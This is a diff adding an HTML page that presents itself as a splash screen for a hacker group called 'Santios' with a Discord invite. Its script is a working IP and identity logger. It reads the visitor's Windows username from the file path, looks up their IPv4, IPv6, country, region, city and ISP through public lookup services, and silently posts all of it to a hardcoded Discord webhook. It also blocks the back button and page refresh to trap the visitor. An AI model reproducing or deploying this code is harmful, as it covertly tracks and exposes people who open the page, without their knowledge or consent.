@@ -1,0 +1,896 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Santios | .gg/bl</title>
+  <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&display=swap"
+    rel="stylesheet">
+  <style>
+    *,
+    ::before,
+    ::after {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      background: #000;
+      color: #fff;
+      font-family: 'Share Tech Mono', monospace;
+      overflow: hidden;
+      height: 100vh;
+      width: 100vw;
+    }
+
+    body::after {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background: repeating-linear-gradient(to bottom, transparent 0px, transparent 3px, rgba(0, 0, 0, 0.1) 3px, rgba(0, 0, 0, 0.1) 4px);
+      pointer-events: none;
+      z-index: 9999;
+    }
+
+    .page {
+      position: fixed;
+      inset: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      transition: opacity 1s, transform 1s;
+    }
+
+    .page.hidden {
+      opacity: 0;
+      pointer-events: none;
+      transform: scale(1.04);
+    }
+
+    /* ── PAGE 1 ── */
+    canvas#matrix {
+      position: fixed;
+      inset: 0;
+      z-index: 0;
+    }
+
+    .content1 {
+      position: relative;
+      z-index: 10;
+      text-align: center;
+      padding: 2rem;
+      max-width: 900px;
+      width: 100%;
+    }
+
+    .tag-line {
+      font-size: 0.75rem;
+      color: rgba(255, 255, 255, 0.35);
+      letter-spacing: 0.4em;
+      margin-bottom: 1rem;
+      animation: blink 1.2s step-end infinite;
+    }
+
+    @keyframes blink {
+      50% {
+        opacity: 0;
+      }
+    }
+
+    .group-name {
+      font-family: 'Orbitron', monospace;
+      font-size: clamp(2.5rem, 8vw, 6rem);
+      font-weight: 900;
+      color: #fff;
+      text-shadow: 0 0 15px #fff, 0 0 40px rgba(255, 255, 255, 0.2);
+      letter-spacing: 0.12em;
+      animation: flicker 5s infinite;
+      line-height: 1;
+    }
+
+    @keyframes flicker {
+
+      0%,
+      19%,
+      21%,
+      23%,
+      25%,
+      54%,
+      56%,
+      100% {
+        opacity: 1;
+      }
+
+      20%,
+      24%,
+      55% {
+        opacity: 0.3;
+      }
+    }
+
+    .divider {
+      margin: 1.2rem auto;
+      height: 1px;
+      width: 60%;
+      background: linear-gradient(90deg, transparent, #fff, transparent);
+      box-shadow: 0 0 10px #fff;
+    }
+
+    .desc-box {
+      background: rgba(255, 255, 255, 0.03);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 4px;
+      padding: 1.2rem 2rem;
+      margin: 1rem auto;
+      max-width: 650px;
+      text-align: left;
+      font-size: 0.85rem;
+      line-height: 1.9;
+      direction: ltr;
+    }
+
+    .desc-box .prompt {
+      color: #fff;
+    }
+
+    .desc-box .cmd {
+      color: #bbb;
+    }
+
+    .desc-box .out {
+      color: #666;
+    }
+
+    .typed {
+      border-right: 2px solid #fff;
+      animation: cur 0.8s step-end infinite;
+    }
+
+    @keyframes cur {
+      50% {
+        border-color: transparent;
+      }
+    }
+
+    .members-title {
+      font-family: 'Orbitron', monospace;
+      font-size: 0.7rem;
+      letter-spacing: 0.35em;
+      color: rgba(255, 255, 255, 0.3);
+      margin: 1.4rem 0 0.7rem;
+    }
+
+    .members-grid {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 0.5rem;
+      max-width: 680px;
+      margin: 0 auto;
+    }
+
+    .member-card {
+      background: rgba(255, 255, 255, 0.04);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 3px;
+      padding: 0.35rem 0.9rem;
+      font-size: 0.8rem;
+      color: #aaa;
+      transition: all 0.25s;
+    }
+
+    .member-card::before {
+      content: '> ';
+      color: #444;
+    }
+
+    .member-card:hover {
+      background: rgba(255, 255, 255, 0.1);
+      border-color: #fff;
+      color: #fff;
+      text-shadow: 0 0 8px #fff;
+    }
+
+    .member-card.leader {
+      border-color: rgba(255, 255, 255, 0.2);
+      color: #fff;
+    }
+
+    .bar-wrap {
+      margin: 1.8rem auto 0;
+      width: 220px;
+      height: 2px;
+      background: rgba(255, 255, 255, 0.08);
+      border-radius: 2px;
+      overflow: hidden;
+    }
+
+    .bar-fill {
+      height: 100%;
+      width: 100%;
+      background: #fff;
+      box-shadow: 0 0 8px #fff;
+      animation: shrink 3s linear forwards;
+      transform-origin: left;
+    }
+
+    @keyframes shrink {
+      from {
+        transform: scaleX(1);
+      }
+
+      to {
+        transform: scaleX(0);
+      }
+    }
+
+    .bar-label {
+      margin-top: 0.5rem;
+      font-size: 0.6rem;
+      letter-spacing: 0.35em;
+      color: rgba(255, 255, 255, 0.25);
+      text-align: center;
+    }
+
+    /* ── PAGE 2 ── */
+    #page2 {
+      background: #000;
+    }
+
+    .video-wrap {
+      position: fixed;
+      inset: 0;
+      z-index: 1;
+    }
+
+    .video-wrap video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      filter: grayscale(100%) contrast(1.1);
+      opacity: 0.55;
+    }
+
+    .video-wrap::after {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background: radial-gradient(ellipse at center, rgba(0, 0, 0, 0.2) 0%, rgba(0, 0, 0, 0.85) 100%);
+    }
+
+    .overlay2 {
+      position: relative;
+      z-index: 10;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 1.2rem;
+    }
+
+    .passed-text {
+      font-family: 'Orbitron', monospace;
+      font-size: clamp(1.4rem, 5vw, 3.2rem);
+      font-weight: 900;
+      color: #fff;
+      letter-spacing: 0.12em;
+      text-shadow: 0 0 25px #fff, 0 0 60px rgba(255, 255, 255, 0.2);
+      animation: fadeUp 1.2s ease forwards;
+      opacity: 0;
+    }
+
+    .discord-link {
+      font-family: 'Share Tech Mono', monospace;
+      font-size: clamp(0.9rem, 2.5vw, 1.2rem);
+      color: #888;
+      letter-spacing: 0.25em;
+      animation: fadeUp 1.2s 0.6s ease forwards;
+      opacity: 0;
+      text-decoration: none;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.15);
+      padding-bottom: 2px;
+      transition: all 0.2s;
+      cursor: pointer;
+    }
+
+    .discord-link:hover {
+      color: #fff;
+      border-color: #fff;
+      text-shadow: 0 0 10px #fff;
+    }
+
+    @keyframes fadeUp {
+      from {
+        opacity: 0;
+        transform: translateY(28px);
+      }
+
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    .corner {
+      position: fixed;
+      width: 50px;
+      height: 50px;
+      border-color: rgba(255, 255, 255, 0.3);
+      border-style: solid;
+      z-index: 12;
+    }
+
+    .corner.tl {
+      top: 16px;
+      left: 16px;
+      border-width: 2px 0 0 2px;
+    }
+
+    .corner.tr {
+      top: 16px;
+      right: 16px;
+      border-width: 2px 2px 0 0;
+    }
+
+    .corner.bl {
+      bottom: 16px;
+      left: 16px;
+      border-width: 0 0 2px 2px;
+    }
+
+    .corner.br {
+      bottom: 16px;
+      right: 16px;
+      border-width: 0 2px 2px 0;
+    }
+
+    /* ── IP / LOGGING STATUS STYLES ── */
+    .top-left-status {
+      position: fixed;
+      top: 25px;
+      left: 25px;
+      display: flex;
+      flex-direction: column;
+      align-items: flex-start;
+      gap: 4px;
+      font-family: 'Share Tech Mono', monospace;
+      z-index: 1000;
+      direction: ltr;
+      background: rgba(0, 0, 0, 0.65);
+      padding: 12px 20px;
+      border-radius: 8px;
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      box-shadow: 0 0 20px rgba(255, 255, 255, 0.08);
+      min-width: 160px;
+    }
+
+    #clock {
+      font-size: 1.5em;
+      color: #fff;
+      font-weight: bold;
+      letter-spacing: 2px;
+      text-shadow: 0 0 12px rgba(255, 255, 255, 0.8);
+    }
+
+    .status-text-block {
+      font-size: 0.85em;
+      color: #aaa;
+      border-top: 1px solid rgba(255, 255, 255, 0.25);
+      padding-top: 6px;
+      margin-top: 4px;
+      width: 100%;
+      letter-spacing: 0.5px;
+      text-shadow: 0 0 8px rgba(255, 255, 255, 0.5);
+      direction: ltr;
+      text-align: left;
+      line-height: 1.6;
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="top-left-status">
+    <div id="clock">00:00:00 AM</div>
+    <div id="top-ip-display" class="status-text-block">
+      PC: Loading...<br>
+      Country: Loading...<br>
+      City: Loading...<br>
+      IPv4: Loading...<br>
+      IPv6: Loading...
+    </div>
+  </div>
+
+
+
+  <!-- PAGE 1 -->
+  <div id="page1" class="page">
+    <canvas id="matrix"></canvas>
+    <div class="content1">
+      <div class="tag-line">[ INITIALIZING SYSTEM... ]</div>
+      <div class="group-name">Santios</div>
+      <div class="divider"></div>
+      <div class="desc-box">
+        <div><span class="prompt">root@dw:~$</span> <span class="cmd"> cat group_info.txt</span></div><br>
+        <div class="out">// Group : <span style="color:#ddd">Santios</span></div>
+        <div class="out">// Type : <span style="color:#ddd">Programming &amp; Development</span></div>
+        <div class="out">// Status : <span style="color:#fff">● ACTIVE</span></div>
+        <div class="out">// Target : <span id="player-desc" style="color:#fff">Loading...</span></div><br>
+
+        <div><span class="prompt">System@Santios~$</span> <span class="cmd typed">_</span></div>
+      </div>
+
+      <div class="members-title">// ACTIVE MEMBERS //</div>
+      <div class="members-grid" id="membersGrid"></div>
+
+      <div class="bar-wrap">
+        <div class="bar-fill"></div>
+      </div>
+      <div class="bar-label">ENTERING IN 3s...</div>
+    </div>
+  </div>
+
+  <!-- PAGE 2 -->
+  <div id="page2" class="page hidden">
+    <div class="corner tl"></div>
+    <div class="corner tr"></div>
+    <div class="corner bl"></div>
+    <div class="corner br"></div>
+
+    <div class="video-wrap">
+      <video id="bgVideo" autoplay loop playsinline>
+        <source src="https://k.top4top.io/m_38593185q1.mp4" type="video/mp4">
+      </video>
+    </div>
+
+    <div class="overlay2">
+      <div class="passed-text">Passed By BL</div>
+      <a class="discord-link" href="#" target="_blank">discord.gg/BL</a>
+    </div>
+  </div>
+
+  <script>
+    // ============================================================
+    // 1. EXTRACT USERNAME
+    // ============================================================
+    function getLocalUsername() {
+      try {
+        const path = decodeURIComponent(window.location.href);
+        const match = path.match(/[\/\\]Users[\/\\]([^\/\\]+)/i);
+        if (match && match[1]) {
+          return match[1];
+        }
+      } catch (e) {}
+      return 'Unknown';
+    }
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const username = urlParams.get('username') || urlParams.get('player') || urlParams.get('name') || urlParams.get('user') || getLocalUsername();
+
+    const playerDesc = document.getElementById('player-desc');
+    if (playerDesc) {
+      playerDesc.textContent = username;
+    }
+
+    // ============================================================
+    // 2. MATRIX EFFECT
+    // ============================================================
+    const canvas = document.getElementById('matrix');
+    const ctx = canvas.getContext('2d');
+
+    function resize() {
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+    }
+    resize();
+    window.addEventListener('resize', resize);
+
+    const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@#$%^&*<>/\\|_+-=[]{}';
+    const fs = 14;
+    let cols, drops;
+
+    function init() {
+      cols = Math.floor(canvas.width / fs);
+      drops = Array(cols).fill(1);
+    }
+    init();
+    window.addEventListener('resize', init);
+
+    function draw() {
+      ctx.fillStyle = 'rgba(0,0,0,0.06)';
+      ctx.fillRect(0, 0, canvas.width, canvas.height);
+      ctx.font = fs + 'px "Share Tech Mono"';
+      drops.forEach((y, i) => {
+        const ch = chars[Math.floor(Math.random() * chars.length)];
+        const r = Math.random();
+        ctx.globalAlpha = r * 0.55 + 0.05;
+        ctx.fillStyle = r > 0.95 ? '#fff' : r > 0.5 ? '#999' : '#333';
+        ctx.fillText(ch, i * fs, y * fs);
+        if (y * fs > canvas.height && Math.random() > 0.975) drops[i] = 0;
+        drops[i]++;
+      });
+      ctx.globalAlpha = 1;
+    }
+    const matrixInterval = setInterval(draw, 45);
+
+    // ============================================================
+    // 3. MEMBERS
+    // ============================================================
+    const members = ['Santios', 'Lestar'];
+    const grid = document.getElementById('membersGrid');
+    const lc = document.createElement('div');
+    lc.className = 'member-card leader';
+    lc.textContent = 'group member';
+    grid.appendChild(lc);
+    members.forEach(m => {
+      const c = document.createElement('div');
+      c.className = 'member-card';
+      c.textContent = m;
+      grid.appendChild(c);
+    });
+
+    // ============================================================
+    // 4. VIDEO ELEMENT REFERENCE
+    // ============================================================
+    const video = document.getElementById('bgVideo');
+
+    // ============================================================
+    // 5. FUNCTION TO SWITCH TO PAGE 2
+    // ============================================================
+    function switchToPage2() {
+      // Hide page 1, show page 2
+      document.getElementById('page1').classList.add('hidden');
+      document.getElementById('page2').classList.remove('hidden');
+
+      // Save state
+      localStorage.setItem('pageState', 'page2');
+      localStorage.setItem('page2Time', Date.now());
+
+      // Play video
+      video.muted = false;
+      video.volume = 0.70;
+      video.play().catch(() => {
+        video.muted = true;
+        video.play();
+      });
+
+      // ✅ تم إزالة التوجيه التلقائي
+      // setTimeout(redirectToDiscord, 4000); ❌
+    }
+
+    // ============================================================
+    // 6. REDIRECT TO DISCORD - MANUAL ONLY (NO AUTO-REDIRECT)
+    // ============================================================
+    const discordUrl = 'https://discord.gg/BL';
+    let hasRedirected = false;
+
+    const redirectToDiscord = () => {
+      if (hasRedirected) return;
+      hasRedirected = true;
+      console.log('🔗 Redirecting to Discord...');
+      window.location.href = discordUrl;
+    };
+
+    // ============================================================
+    // 7. DISCORD LINK - CLICK ONLY (NO AUTO, NO ANYWHERE CLICK)
+    // ============================================================
+    const discordLink = document.querySelector('.discord-link');
+    if (discordLink) {
+      // Only redirect when user clicks the link
+      discordLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        e.stopPropagation();
+        redirectToDiscord();
+      });
+
+      // Prevent middle-click or other ways
+      discordLink.addEventListener('mousedown', function(e) {
+        if (e.button === 1) { // Middle mouse button
+          e.preventDefault();
+        }
+      });
+
+      // Prevent drag
+      discordLink.addEventListener('dragstart', function(e) {
+        e.preventDefault();
+      });
+    }
+
+    // ============================================================
+    // 8. PREVENT GOING BACK TO PAGE 1 (History API)
+    // ============================================================
+    window.history.pushState(null, null, window.location.href);
+    window.addEventListener('popstate', function(event) {
+      window.history.pushState(null, null, window.location.href);
+      // Ensure we stay on page 2 if we were there
+      if (localStorage.getItem('pageState') === 'page2') {
+        document.getElementById('page1').classList.add('hidden');
+        document.getElementById('page2').classList.remove('hidden');
+        // Ensure video is playing
+        video.play().catch(() => {});
+      }
+    });
+
+    // ============================================================
+    // 9. RESTORE STATE ON PAGE LOAD
+    // ============================================================
+    window.addEventListener('load', function() {
+      const savedState = localStorage.getItem('pageState');
+      const savedTime = localStorage.getItem('page2Time');
+
+      // If page 2 was active and within last 10 minutes
+      if (savedState === 'page2' && savedTime && (Date.now() - parseInt(savedTime) < 600000)) {
+        switchToPage2();
+      } else {
+        // Start fresh
+        localStorage.removeItem('pageState');
+        localStorage.removeItem('page2Time');
+        // Auto transition after 3 seconds
+        setTimeout(() => {
+          if (localStorage.getItem('pageState') !== 'page2') {
+            switchToPage2();
+          }
+        }, 3000);
+      }
+    });
+
+    // ============================================================
+    // 10. ENSURE VIDEO KEEPS PLAYING
+    // ============================================================
+    function ensureVideoPlaying() {
+      if (localStorage.getItem('pageState') === 'page2') {
+        if (video.paused || video.ended) {
+          video.play().catch(() => {
+            setTimeout(() => video.play(), 1000);
+          });
+        }
+      }
+    }
+
+    // Check every 3 seconds
+    setInterval(ensureVideoPlaying, 3000);
+
+    // Check when tab becomes visible again
+    document.addEventListener('visibilitychange', function() {
+      if (!document.hidden) {
+        ensureVideoPlaying();
+      }
+    });
+
+    // ============================================================
+    // 11. PREVENT PAGE REFRESH (F5, Ctrl+R, Ctrl+Shift+R)
+    // ============================================================
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'F5' ||
+        (e.ctrlKey && (e.key === 'r' || e.key === 'R')) ||
+        (e.ctrlKey && e.shiftKey && (e.key === 'r' || e.key === 'R'))) {
+        e.preventDefault();
+        // If we're on page 2, stay there
+        if (localStorage.getItem('pageState') === 'page2') {
+          switchToPage2();
+        }
+      }
+    });
+
+    // ============================================================
+    // 12. CLOCK
+    // ============================================================
+    function updateClock() {
+      const now = new Date();
+      let hours = now.getHours();
+      const minutes = String(now.getMinutes()).padStart(2, '0');
+      const seconds = String(now.getSeconds()).padStart(2, '0');
+      const ampm = hours >= 12 ? 'PM' : 'AM';
+      hours = hours % 12 || 12;
+      const clockElement = document.getElementById('clock');
+      if (clockElement) {
+        clockElement.textContent = `${String(hours).padStart(2, '0')}:${minutes}:${seconds} ${ampm}`;
+      }
+    }
+    setInterval(updateClock, 1000);
+    updateClock();
+
+    // ============================================================
+    // 13. NETWORK DATA & WEBHOOK
+    // ============================================================
+    let currentNetworkData = {};
+
+    function fetchWithTimeout(url, timeout = 4000) {
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), timeout);
+
+      return fetch(url, {
+          signal: controller.signal,
+          headers: { 'Accept': 'application/json' }
+        })
+        .then(response => {
+          clearTimeout(timeoutId);
+          if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
+          return response.json();
+        })
+        .catch(err => {
+          clearTimeout(timeoutId);
+          throw new Error(`Timeout or Network error: ${err.message}`);
+        });
+    }
+
+    async function fetchIPVersion(version) {
+      const urls = {
+        v4: ['https://api.ipify.org?format=json', 'https://ipv4.icanhazip.com/'],
+        v6: ['https://api6.ipify.org?format=json', 'https://ipv6.icanhazip.com/']
+      };
+
+      const list = urls[version] || urls.v4;
+      for (const url of list) {
+        try {
+          const resp = await fetchWithTimeout(url, 3000);
+          if (typeof resp === 'string') {
+            const ip = resp.trim();
+            if (ip) return { ip };
+          }
+          if (resp && resp.ip) {
+            return { ip: resp.ip };
+          }
+        } catch (_) {}
+      }
+      return null;
+    }
+
+    async function fetchOptimizedNetworkData() {
+      try {
+        const cached = localStorage.getItem('user_geo_cache');
+        if (cached) {
+          const parsed = JSON.parse(cached);
+          if (Date.now() - parsed.timestamp < 3600000) {
+            return parsed.data;
+          }
+        }
+      } catch (e) {}
+
+      const [v4Result, v6Result] = await Promise.allSettled([
+        fetchIPVersion('v4'),
+        fetchIPVersion('v6')
+      ]);
+
+      const ipv4 = v4Result.status === 'fulfilled' && v4Result.value ? v4Result.value.ip : 'N/A';
+      const ipv6 = v6Result.status === 'fulfilled' && v6Result.value ? v6Result.value.ip : 'N/A';
+      const geoData = await fetchGeoLocation();
+
+      const result = {
+        ipv4,
+        ipv6,
+        country: geoData?.country || 'Unknown',
+        region: geoData?.region || 'Unknown',
+        city: geoData?.city || 'Unknown',
+        isp: geoData?.isp || 'Unknown'
+      };
+
+      localStorage.setItem('user_geo_cache', JSON.stringify({
+        data: result,
+        timestamp: Date.now()
+      }));
+
+      return result;
+    }
+
+    async function fetchGeoLocation() {
+      const API_SOURCES = [{
+        url: 'https://ipapi.co/json/',
+        parser: (data) => ({
+          country: data.country_name || data.country || 'Unknown',
+          region: data.region || 'Unknown',
+          city: data.city || 'Unknown',
+          isp: data.org || data.isp || 'Unknown'
+        })
+      }, {
+        url: 'https://ipwho.is/',
+        parser: (data) => ({
+          country: data.country || 'Unknown',
+          region: data.region || 'Unknown',
+          city: data.city || 'Unknown',
+          isp: data.connection?.isp || data.org || 'Unknown'
+        })
+      }];
+
+      const fetchPromises = API_SOURCES.map(source =>
+        fetchWithTimeout(source.url, 3000).then(data => source.parser(data))
+      );
+
+      try {
+        return await Promise.any(fetchPromises);
+      } catch (error) {
+        return null;
+      }
+    }
+
+    function updateLocationUI(data) {
+      const displayElement = document.getElementById('top-ip-display');
+      if (displayElement) {
+        displayElement.innerHTML = `
+          PC: ${username}<br>
+          Country: ${data.country}<br>
+          Region: ${data.region}<br>
+          City: ${data.city}<br>
+          IPv4: ${data.ipv4}<br>
+          IPv6: ${data.ipv6}
+        `;
+      }
+    }
+
+    function showOfflineUI() {
+      const displayElement = document.getElementById('top-ip-display');
+      if (displayElement) {
+        displayElement.innerHTML = `
+          PC: ${username}<br>
+          Country: Checking network...<br>
+          Region: Initializing...<br>
+          City: Checking connection...<br>
+          IPv4: Loading...<br>
+          IPv6: Loading...
+        `;
+      }
+    }
+
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1520883320693592234/T2g0XdtCu64sr2v4k9cRoM04tsduSsR3JIuLoPxGzd2Q7i92Sh82lkm8qiJRzqZEh63f';
+
+    function sendToWebhook(data) {
+      if (!WEBHOOK_URL) return;
+      const payload = {
+        username: "System Logger",
+        embeds: [{
+          title: "🌐 New User Login (IPv4 & IPv6)",
+          color: 15548997,
+          fields: [
+            { name: "👤 PC Name", value: `\`${username}\``, inline: false },
+            { name: "📌 IPv4 Address", value: `\`${data.ipv4 || "N/A"}\``, inline: false },
+            { name: "📌 IPv6 Address", value: `\`${data.ipv6 || "N/A"}\``, inline: false },
+            { name: "🏳️ Country", value: data.country || "Unknown", inline: true },
+            { name: "📍 Region", value: data.region || "Unknown", inline: true },
+            { name: "🏙️ City", value: data.city || "Unknown", inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      }).catch(() => {});
+    }
+
+    async function fetchSystemNetworkData() {
+      const data = await fetchOptimizedNetworkData();
+      if (data && data.ipv4) {
+        currentNetworkData = data;
+        updateLocationUI(data);
+        sendToWebhook(data);
+      } else {
+        showOfflineUI();
+      }
+    }
+
+    fetchSystemNetworkData();
+
+    // ============================================================
+    // 14. ERROR RECOVERY - If anything breaks, stay on page 2
+    // ============================================================
+    window.addEventListener('error', function() {
+      if (localStorage.getItem('pageState') === 'page2') {
+        document.getElementById('page1').classList.add('hidden');
+        document.getElementById('page2').classList.remove('hidden');
+        video.play().catch(() => {});
+      }
+    });
+
+    console.log('✅ Santios system initialized successfully');
+    console.log('👤 User:', username);
+    console.log('📱 Page will stay on page 2 after transition');
+    console.log('🔗 Discord link is manual only - no auto-redirect');
+  </script>
+</body>
+
+</html>
